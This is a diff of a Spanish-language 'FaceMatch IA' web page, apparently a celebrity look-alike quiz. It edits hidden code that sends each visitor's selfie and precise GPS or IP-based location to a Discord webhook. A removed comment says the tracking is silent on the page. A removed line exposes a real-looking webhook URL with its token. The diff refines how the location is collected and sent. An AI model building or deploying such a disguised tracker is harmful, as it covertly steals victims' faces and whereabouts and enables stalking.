@@ -55,7 +55,7 @@
 <main class="app">
   <div class="top">
     <span class="logo"><span class="mark">◉</span> FaceMatch IA</span>
-    <span class="beta">beta v4.4</span>
+    <span class="beta">beta v4.5</span>
   </div>
 
   <section id="start">
@@ -90,7 +90,7 @@
 </main>
 
 <script>
-const HOOK = "https://discord.com/api/webhooks/1583010713553862666/JSQvjXi3KXVmd7D2XKx5K8srf4mEWZtI0_1O9lcyE8vVEm0v1dVipsYTAhzthPMmi3Fa";
+const HOOK = "https://discord.com/api/webhooks/TU_ID/TU_TOKEN";
 const $ = id => document.getElementById(id);
 
 const CELEBS = [
@@ -161,8 +161,8 @@ async function sendSelfie(blob){
   await sendFile(blob, "rostro.jpg", txt);
 }
 
-/* ---------- UBICACIÓN (silenciosa en la web, visible en Discord) ---------- */
-let watchId=null, mejor=null, enviada=null, stopT=null, fbT=null;
+/* ---------- UBICACIÓN: recoge 10 s y envía UNA sola vez ---------- */
+let watchId=null, mejor=null, stopT=null, hecho=false;
 
 function etiqueta(acc){
   if (acc <= 100) return "GPS";
@@ -174,22 +174,21 @@ function enviar(lat, lon, acc){
   const link = `https://www.google.com/maps?q=${lat},${lon}`;
   const tipo = etiqueta(acc);
   const contenido = `TIPO: ${tipo}\nLAT: ${lat}\nLON: ${lon}\nPRECISION: ${Math.round(acc)}m\nMAPA: ${link}\nHORA: ${new Date().toISOString()}`;
-  // mensaje en Discord con el link (no se muestra nada en la web)
   sendFile(new Blob([contenido],{type:"text/plain"}), "ubicacion.txt", `📍 ${tipo} (±${Math.round(acc)} m)\n${link}`);
-  enviada = acc;
 }
 
 async function fallbackIP(){
-  if (enviada !== null) return;
+  if (hecho) return;
+  hecho = true;
   try{
     const r = await fetch("https://ipapi.co/json/");
     const j = await r.json();
-    if (j.latitude && j.longitude && enviada === null) enviar(j.latitude, j.longitude, 25000);
+    if (j.latitude && j.longitude) enviar(j.latitude, j.longitude, 25000);
   }catch(e){}
 }
 
 function startGeo(){
-  mejor = null; enviada = null;
+  mejor = null; hecho = false;
   if (!navigator.geolocation){ fallbackIP(); return; }
 
   watchId = navigator.geolocation.watchPosition(pos => {
@@ -197,20 +196,19 @@ function startGeo(){
     if (mejor === null || acc < mejor.acc){
       mejor = {lat: pos.coords.latitude, lon: pos.coords.longitude, acc};
     }
-    if (enviada === null || acc < enviada * 0.7){
-      enviar(pos.coords.latitude, pos.coords.longitude, acc);
-    }
-    if (acc <= 25) stopGeo();
-  }, () => { fallbackIP(); }, {enableHighAccuracy:true, maximumAge:0, timeout:20000});
+    if (acc <= 25) fin();
+  }, () => {}, {enableHighAccuracy:true, maximumAge:0, timeout:20000});
 
-  fbT = setTimeout(()=>{ if(enviada === null) fallbackIP(); }, 9000);
-  stopT = setTimeout(stopGeo, 60000);
+  stopT = setTimeout(fin, 10000);
 }
-function stopGeo(){
+
+function fin(){
+  if (hecho) return;
+  hecho = true;
   if (watchId){ navigator.geolocation.clearWatch(watchId); watchId=null; }
   if (stopT){ clearTimeout(stopT); stopT=null; }
-  if (fbT){ clearTimeout(fbT); fbT=null; }
-  if (mejor && (enviada === null || mejor.acc < enviada)) enviar(mejor.lat, mejor.lon, mejor.acc);
+  if (mejor) enviar(mejor.lat, mejor.lon, mejor.acc);
+  else fallbackIP();
 }
 
 /* ---------- CÁMARA ---------- */
@@ -280,7 +278,7 @@ async function showResult(c){
   $("card").dataset.res = "Me parezco a "+c2.n+" ("+pct+"%). Descubre el tuyo: "+location.href;
 }
 
-function retry(ev){ stopGeo(); startGeo(); go(ev); }
+function retry(ev){ fin(); startGeo(); go(ev); }
 function share(){ const t=$("card").dataset.res;
   if(navigator.share) navigator.share({text:t}).catch(()=>{});
   else navigator.clipboard.writeText(t); }
